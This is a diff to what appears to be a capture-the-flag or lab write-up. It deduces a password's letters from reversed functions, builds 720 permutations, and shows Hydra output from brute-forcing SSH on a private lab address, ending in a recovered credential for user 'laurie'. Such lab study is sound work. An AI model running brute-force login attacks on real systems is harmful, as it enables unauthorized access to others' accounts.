@@ -583,10 +583,26 @@ char getme12()
 ```
 
 For the remaining 7 missing characters we don't have a function with a return value. But we have separated functions and separated return values.
-So the password probabably will contain the following characters `eahrIpt`. As also in an encryption tool like hashcat only the first character in brute force mode is from lower or capital letters, we will try this assumption here to. So the letters `eahrpt`need to be
-
+So the password probabably will contain the following characters `eahrIpt`. As also in an encryption tool like hashcat only the first character in brute force mode is from lower or capital letters, we will try this assumption here to. So from the characters `eahrpt` we have to create all possible combinations (6! = 720) and embed them between the other characters.
 
 ## Bruteforce password
+
+The following script can be used to first run a programm to brute force all possible combinations for our password. Afterwards they get hashed and we'll use hydra to see if one of them fits to the user _laurie_.
+the files are in the project folder.
+
+```console
+Hydra v9.0 (c) 2019 by van Hauser/THC - Please do not use in military or secret service organizations, or for illegal purposes.
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2023-01-17 17:32:36
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 720 login tries (l:1/p:720), ~180 tries per task
+[DATA] attacking ssh://192.168.56.101:22/
+[STATUS] 44.00 tries/min, 44 tries in 00:01h, 676 to do in 00:16h, 4 active
+[STATUS] 31.00 tries/min, 93 tries in 00:03h, 627 to do in 00:21h, 4 active
+[STATUS] 29.14 tries/min, 204 tries in 00:07h, 516 to do in 00:18h, 4 active
+[22][ssh] host: 192.168.56.101   login: laurie   password: 330b845f32185747e4f8ca15d40ca59796035c89ea809fb5d30f4da83ecf45a4
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2023-01-17 17:41:15
+```
 
 Use `330b845f32185747e4f8ca15d40ca59796035c89ea809fb5d30f4da83ecf45a4` to log in as user _laurie_ via ssh.
 
